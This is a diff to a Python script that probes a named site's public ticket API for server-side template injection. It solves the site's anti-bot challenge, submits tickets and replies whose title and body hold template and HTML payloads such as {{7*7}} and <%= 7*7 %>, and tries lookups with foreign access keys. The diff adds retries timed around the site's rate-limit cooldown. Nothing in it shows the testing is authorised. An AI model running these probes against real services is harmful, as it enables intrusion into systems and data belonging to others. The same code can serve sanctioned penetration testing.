@@ -43,28 +43,31 @@ def solve(q):
 def challenge():
     code, b, _, _ = curl("GET", R + "/api/tickets/public?action=challenge", extra=RO)
     if code != 200:
+        print("challenge code", code, b[:200], flush=True)
         return None, None, None
     ch = json.loads(b).get("challenge") or {}
     q = str(ch.get("question", ""))
     return ch.get("token", ""), q, solve(q)
 
-print("### richguyone guest ticket SSTI probe v4", flush=True)
-tok = q = ans = None
-for i in range(3):
+PAY = "{{7*7}}|${7*7}|#{7*7}|<%= 7*7 %>|{{7*'7'}}|{{= 7*7 }}|<b>bold</b>&amp;"
+
+print("### richguyone guest ticket SSTI probe v5 (with cooldown retry)", flush=True)
+created = False
+for attempt in range(4):
     tok, q, ans = challenge()
-    print("challenge try", i, "q=", repr(q), "ans=", ans, "tok=", bool(tok), flush=True)
-    if tok and ans: break
-    time.sleep(2)
-if tok and ans:
-    PAY = "{{7*7}}|${7*7}|#{7*7}|<%= 7*7 %>|{{7*'7'}}|{{= 7*7 }}|<b>bold</b>&amp;"
+    print("attempt", attempt, "q=", repr(q), "ans=", ans, "tok", bool(tok), flush=True)
+    if not (tok and ans):
+        time.sleep(5)
+        continue
     form = ["-F", "action=create", "-F", "challengeToken=" + tok, "-F", "challengeAnswer=" + ans,
             "-F", "verifyMethod=password_history", "-F", "category=other", "-F", "priority=normal",
             "-F", "guestAccountRef=guestprobe9", "-F", "guestHistoricalPassword=abcd1234", "-F", "guestAgentRef=agentx",
             "-F", "guestContact=probe@example.com", "-F", "relatedTaskName=x", "-F", "relatedChannelRef=x",
             "-F", "title=probe " + PAY,
             "-F", "body=probe body " + PAY]
-    code, b = show("rg-create", "POST", R + "/api/tickets/public", extra=RO, form=form, timeout=25, maxlen=1500)
+    code, b = show("rg-create-a%d" % attempt, "POST", R + "/api/tickets/public", extra=RO, form=form, timeout=25, maxlen=1500)
     if code == 200:
+        created = True
         try:
             j = json.loads(b); tn = (j.get("ticket") or {}).get("ticketNo"); ak = j.get("accessKey")
             print("CREATED", tn, ak, flush=True)
@@ -73,13 +76,18 @@ if tok and ans:
             open("rg_lookup_own.json", "wb").write(b3)
             form2 = ["-F", "action=reply", "-F", "ticketNo=" + tn, "-F", "accessKey=" + ak, "-F", "body=reply " + PAY]
             show("rg-reply", "POST", R + "/api/tickets/public", extra=RO, form=form2, maxlen=2000)
+            time.sleep(2)
             code5, b5 = show("rg-lookup2", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": tn, "accessKey": ak}, ctype="application/json", extra=RO, maxlen=4000)
             open("rg_lookup_own2.json", "wb").write(b5)
             show("rg-lookup-bad", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": tn, "accessKey": P1}, ctype="application/json", extra=RO, maxlen=400)
-            # also action=lookup with wrong/no action fields to see error echo
-            show("rg-pub-noact", "POST", R + "/api/tickets/public", {"action": "create", "title": P1}, ctype="application/json", extra=RO, maxlen=400)
         except Exception as e:
             print("parse err", e, flush=True)
+        break
+    if code == 429:
+        print("cooldown sleep 190", flush=True)
+        time.sleep(190)
     else:
-        show("rg-lookup-any", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": P1, "accessKey": P2}, ctype="application/json", extra=RO, maxlen=400)
+        time.sleep(3)
+if not created:
+    show("rg-lookup-any", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": P1, "accessKey": P2}, ctype="application/json", extra=RO, maxlen=400)
 print("DONE", flush=True)
